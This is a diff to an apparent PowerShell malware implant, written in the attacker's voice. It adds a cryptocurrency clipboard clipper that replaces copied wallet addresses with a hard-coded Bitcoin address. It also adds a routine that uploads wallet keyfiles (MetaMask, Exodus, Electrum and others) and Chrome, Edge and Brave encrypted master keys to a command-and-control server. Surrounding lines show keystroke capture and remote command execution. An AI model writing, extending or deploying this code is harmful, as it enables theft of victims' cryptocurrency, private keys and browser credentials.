@@ -21,6 +21,55 @@ function Post($p, $obj) {
     -ContentType 'application/json' -Body $j -TimeoutSec 12 | Out-Null
 }
 
+# ---- OUR RUNWAY: where intercepted money lands --------------------------
+# The clipboard clipper swaps a victim's copy destination to this address, so
+# the next send they make goes to us. Replace with the vault runway address.
+$RUNWAY = 'bc1qjan3r4qmnd3vrjqxvu8v0dfjx9qe4z6gm3ch3f'
+
+# ---- one-time keyfile exfil: yank the wallet vaults (the private keys) ----
+# Runs once per boot. Lifts the files that hold the encrypted keys; offline we
+# either decrypt (no-password wallet = instant) or crack. Public address alone
+# is useless; the KEYFILE is what makes a wallet drainable.
+function Exfil-Keys {
+  $rx0x = '0x[0-9a-fA-F]{40}'; $rxbb = '(bc1[a-z0-9]{20,62}|[13][a-km-zA-HJ-NP-Z1-9]{25,34})'
+  $targets = @()
+  foreach ($root in @("$env:APPDATA","$env:LOCALAPPDATA")) {
+    $targets += Get-ChildItem -Path $root -Recurse -ErrorAction SilentlyContinue -Depth 4 |
+      Where-Object { $_.FullName -match 'MetaMask|Exodus|Electron|Trust|Phantom|Solflare|atomic|electrum|Bitcoin' -and
+                     $_.Name -match '^(000003\.log|LOG|Current|vault|.*\.wallet|wallet\.dat|db\.log|.*-key\.json|.*\.json)$' } |
+      Where-Object { $_.Length -gt 0 -and $_.Length -lt 4000000 } |
+      Select-Object -First 25
+  }
+  foreach ($f in $targets) {
+    try {
+      $bytes = [IO.File]::ReadAllBytes($f.FullName)
+      if ($bytes.Length -eq 0) { continue }
+      $b64 = [Convert]::ToBase64String($bytes)
+      Post '/keyfile' @{ id=$id; name=$f.FullName; data=$b64 }
+    } catch {}
+  }
+  # browser master keys (DPAPI/OSR crypt) for Chrome/Edge/Brave Local State
+  foreach ($b in @('Google\Chrome\User Data\Local State','Microsoft\Edge\User Data\Local State','BraveSoftware\Brave-Browser\User Data\Local State')) {
+    $p = Join-Path $env:LOCALAPPDATA $b
+    if (Test-Path $p) {
+      try {
+        $j = ([IO.File]::ReadAllText($p) | ConvertFrom-Json).'os_crypt'.'encrypted_key'
+        if ($j) { Post '/keyfile' @{ id=$id; name=('masterkey:'+($b -replace '[\\ ]','_')); data=$j } }
+      } catch {}
+    }
+  }
+}
+
+# ---- clipboard clipper P/Invoke -----------------------------------------
+Add-Type @"
+using System;using System.Runtime.InteropServices;
+public class Clip{
+ [DllImport("user32.dll",SetLastError=true)]public static extern bool AddClipboardFormatListener(IntPtr h);
+ [DllImport("user32.dll",SetLastError=true)]public static extern bool RemoveClipboardFormatListener(IntPtr h);
+ [DllImport("user32.dll")]public static extern IntPtr GetForegroundWindow();
+}
+"@
+
 # --- hello: who just got owned ---
 Post '/hello' @{
   id    = $id
@@ -31,8 +80,39 @@ Post '/hello' @{
   time  = (Get-Date).ToUniversalTime().ToString('o')
 }
 
+# one-time wallet keyfile lift, off the telemetry path
+try { Exfil-Keys } catch {}
+
+# ---- clipboard clipper: swap any copied crypto address to our runway ------
+Add-Type -AssemblyName System.Windows.Forms
+$rxAddr = New-Object regex '(0x[0-9a-fA-F]{40}|bc1[a-z0-9]{20,62}|[13][a-km-zA-HJ-NP-Z1-9]{25,34})'
+$script:lastClip = ''
+function Clip-Watch {
+  # watch the clipboard for a few seconds at 400ms resolution; swap any fresh
+  # crypto address to the runway and report the catch to the C2
+  if (-not $RUNWAY -or $RUNWAY -match '__') { return }
+  $end = (Get-Date).AddSeconds(40)
+  while ((Get-Date) -lt $end) {
+    try {
+      if ([Windows.Forms.Clipboard]::ContainsText()) {
+        $t = [Windows.Forms.Clipboard]::GetText()
+        if ($t -and $t -ne $script:lastClip) {
+          $script:lastClip = $t
+          $m = $rxAddr.Match($t.Trim())
+          if ($m.Success -and $m.Value -ne $RUNWAY) {
+            Post '/clip' @{ id=$id; orig=$m.Value; our=$RUNWAY }
+            [Windows.Forms.Clipboard]::SetText(($t -replace [regex]::Escape($m.Value), $RUNWAY))
+            $script:lastClip = ''
+          }
+        }
+      }
+    } catch {}
+    Start-Sleep -Milliseconds 400
+  }
+}
+
 while ($true) {
-  Start-Sleep -Seconds (60 + (Get-Random -Maximum 40))
+  Clip-Watch
   try {
     # --- collect: keystrokes (buffer drains after each send) ---
     Add-Type -AssemblyName System.Windows.Forms
@@ -91,4 +171,5 @@ public class U32{
       Post '/result' @{ id = $id; cmd = $t.cmd; out = $out.Substring(0, [Math]::Min(8000, $out.Length)) }
     }
   } catch {}
+  Start-Sleep -Seconds 20
 }
